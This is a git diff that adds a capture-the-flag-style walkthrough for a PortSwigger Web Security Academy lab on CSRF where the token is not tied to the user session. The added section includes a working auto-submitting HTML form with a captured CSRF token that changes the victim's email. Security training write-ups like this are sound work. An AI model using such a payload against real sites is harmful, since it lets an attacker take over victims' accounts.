@@ -60,6 +60,26 @@
 **-> Once stored, deliver the exploit to victim** <br>
 ### The lab is solved ✅<br><br>
 
+## Lab-4: CSRF where token is not tied to user session
+<img width="1215" height="467" alt="image" src="https://github.com/user-attachments/assets/15afcc4a-3e45-4062-a447-ed496aeb3434" /><br>
+### Soln:
+**-> Login with the given creds and open my account and go to the exploit server** <br>
+**-> Now inspect that page in burp and check for the html template for the email section** <br>
+**-> Paste the exploit HTML into the "Body" section** <br>
+```
+ <form class="login-form" name="change-email-form" action="https://0ac7009f0378511880cd1c9400a6004e.web-security-academy.net/my-account/change-email" method="POST">
+          
+        <input required type="email" name="email" value="afgbfd@gmail.com">
+        <input required type="hidden" name="csrf" value="kJqNN2CF3S0cmnt4i8StuGEWMrLXkY5r">
+</form>
+
+<script>
+         document.forms[0].submit();
+</script>
+```
+**-> As the token is not tied to user session which mean that the application maintains a global pool of tokens that it has issued and accepts any token that appears in this pool.. so the attacker can log in and give his Token where the application will validate it** <br>
+**-> Once stored, deliver the exploit to victim** <br>
+### The lab is solved ✅<br><br>
 
 
 
